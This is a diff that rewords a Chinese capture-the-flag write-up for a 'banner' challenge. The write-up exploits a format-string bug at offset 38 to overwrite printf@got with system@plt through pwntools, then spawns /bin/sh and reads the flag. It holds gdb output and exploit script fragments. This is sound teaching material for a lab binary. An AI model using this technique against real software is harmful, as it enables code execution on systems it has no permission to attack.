@@ -1,6 +1,6 @@
 # banner 题解
 
-这题是格式化字符串，而且运气不错——改完 GOT 之后程序还会再 `printf` 一次，第二次输入直接就是命令。
+标题和署名会分别交给 `printf`。标题处可以利用格式串改 GOT；程序稍后还会用署名再调用一次 `printf`，正好能把它变成命令执行。
 
 ```
 $ checksec --file=banner
@@ -12,9 +12,9 @@ $ checksec --file=banner
     Stripped:   No
 ```
 
-Partial RELRO，GOT 可写；No PIE，地址固定。就这两个条件，基本就是冲着 GOT 去的。这题没 strip，`main`、`read_input` 这些名字都在。
+这里用得上的是 Partial RELRO 和 No PIE：`printf@got` 可写，地址也固定。符号没被 strip，调试时能直接看到 `main`。
 
-跑一下：
+程序先收标题，再收署名：
 
 ```
 ADCTF 横幅生成器 v0.4
@@ -37,7 +37,7 @@ ADCTF 横幅生成器 v0.4
 
 *图 1*
 
-在标题里写 `%p.%p.%p`：
+我先在标题里放 `%p.%p.%p` 看看栈上会读出什么：
 
 ```
 横幅标题：
@@ -45,21 +45,21 @@ ADCTF 横幅生成器 v0.4
 0x7ffc1234.0x100.0x7f...
 ```
 
-数字出来了。Ghidra 里 `main` 是这样：
+输入被当成格式串处理了。Ghidra 里能看到两次 `printf` 都直接用了用户输入：
 
 ![main](images/02-main-ghidra.png)
 
 *图 2：Ghidra 里 main，两次 printf 都直接拿用户输入当格式串*
 
-两次 `printf` 都直接拿用户输入当格式化字符串，后面没有参数，于是顺着栈往上读。`%p` 读，`%n` 写。
+调用时没有提供对应的格式参数，所以 `%p` 会把栈上的值打印出来，`%n` 则能把已输出字符数写到指定地址。
 
-偏移是 38：发一串 `%1$p` 到 `%40$p`，前面放 8 个 `A`，`%38$p` 正好读回 `0x4141414141414141`，也就是缓冲区开头的 8 个字节对应 `%38$n`。
+我把 8 个 `A` 放在格式串开头，再依次试 `%1$p` 到 `%40$p`；`%38$p` 打出了 `0x4141414141414141`，因此写入参数的偏移是 38。
 
 ![offset](images/03-offset.png)
 
 *图 3：%38$p 就是我们填的 8 个 A*
 
-程序里 `printf` 和 `system` 都有，用 gdb 直接问地址：
+先用 gdb 确认两个 PLT 地址：
 
 ```
 pwndbg> p printf
@@ -68,7 +68,7 @@ pwndbg> p system
 $2 = {<text variable, no debug info>} 0x401040 <system@plt>
 ```
 
-GOT 表里 `printf` 的位置也能直接看：
+`printf@got` 的地址在 GOT 表里：
 
 ```
 pwndbg> got
@@ -77,21 +77,21 @@ pwndbg> got
 [0x404018] read@GLIBC_2.2.5   -> 0x401066 (read@plt+6)
 ```
 
-把 `printf@got`（`0x404010`）写成 `system@plt`（`0x401040`），第二次 `printf(sign)` 就成了 `system(sign)`。
+把 `printf@got`（`0x404010`）改成 `system@plt`（`0x401040`），署名处的调用就会变成 `system(sign)`。
 
-程序里有个没人调用的函数，只执行 `system("true")`，它唯一的作用就是让二进制链上 `system@plt`。跳过去只会执行 `true`，没 shell。
+`system@plt` 是由一个只执行 `system("true")` 的函数带进来的；不需要跳到那个函数，我们只用它的 PLT 地址。
 
 ![got](images/04-got.png)
 
 *图 4：printf@got 和 system@plt*
 
-要写 `0x404010 = 0x401040`，也就是 `40 10 40 00 00 00 00 00`：低 2 字节 `0x1040` = 4160，高 2 字节 `0x0040` = 64。`%hn` 一次写 2 字节，按顺序写两段就行，pwntools 一行：
+目标地址和值确定后，让 pwntools 按偏移 38 生成 `%hn` 写入：
 
 ```python
 payload = fmtstr_payload(38, {0x404010: 0x401040})
 ```
 
-完整 exp：
+脚本先用标题改 GOT，再把 `/bin/sh` 作为署名发出：
 
 ```python
 #!/usr/bin/env python3
@@ -118,9 +118,7 @@ p.sendline(b'cat /flag')
 print(p.recvall(timeout=3).decode(errors='replace'), end='')
 ```
 
-第一次输入负责写 GOT，第二次输入就是 `system` 的参数。
-
-跑一下：
+本地运行结果：
 
 ```
 $ python3 solve.py
